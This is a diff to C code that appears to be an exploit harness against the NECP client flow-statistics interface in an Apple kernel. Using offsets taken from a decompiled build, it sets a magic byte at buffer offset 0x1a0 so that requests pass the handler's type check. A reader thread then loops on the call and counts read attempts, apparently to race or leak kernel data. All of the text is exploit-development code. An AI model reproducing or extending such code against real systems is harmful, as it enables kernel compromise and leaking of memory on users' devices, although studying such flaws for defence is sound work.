@@ -70,11 +70,16 @@
 
 /*
  * Stats request buffer for GET_FLOW_STATISTICS. From the 26.5.2 decompilation
- * (necp_client_get_flow_statistics.c:154), the handler checks byte[1] == 0x06 and
- * returns EOPNOTSUPP (45) otherwise. The buffer is copyin'd as 0x1ac bytes; we set
- * byte[1] = 0x06 to pass the check, rest zeroed.
+ * (necp_client_get_flow_statistics.c:154), the handler checks
+ *   uStack_8c._4_1_ == 0x06   (else returns EOPNOTSUPP = 45)
+ * The buffer is copyin'd (0x1ac bytes) into the stack frame starting at uStack_230.
+ * uStack_8c is at stack offset 0x8c; ._4_1_ is byte +4 => stack offset 0x90.
+ * => the checked byte is at buffer offset 0x230 - 0x90 = 0x1a0 (416).
+ * Set stats_req[0x1a0] = 0x06. We also set [1]=0x06 defensively in case the
+ * layout differs between 26.5.2 and 27 beta.
  */
-#define STATS_REQ_MAGIC_BYTE1   0x06
+#define STATS_REQ_MAGIC_OFF     0x1a0
+#define STATS_REQ_MAGIC_BYTE    0x06
 
 /* Public counters. */
 volatile unsigned long g_read_attempts = 0;
@@ -225,7 +230,8 @@ static void *reader(void *arg)
     uint8_t stats_req[FLOW_STATS_SIZE];
     uint8_t stats_out[FLOW_STATS_SIZE];
     memset(stats_req, 0, sizeof(stats_req));
-    stats_req[1] = STATS_REQ_MAGIC_BYTE1;   /* 0x06 — passes the type check */
+    stats_req[STATS_REQ_MAGIC_OFF] = STATS_REQ_MAGIC_BYTE;   /* 0x06 @ 0x1a0 */
+    stats_req[1] = STATS_REQ_MAGIC_BYTE;                     /* defensive */
     memset(stats_out, 0, sizeof(stats_out));
 
     while (!g_stop) {
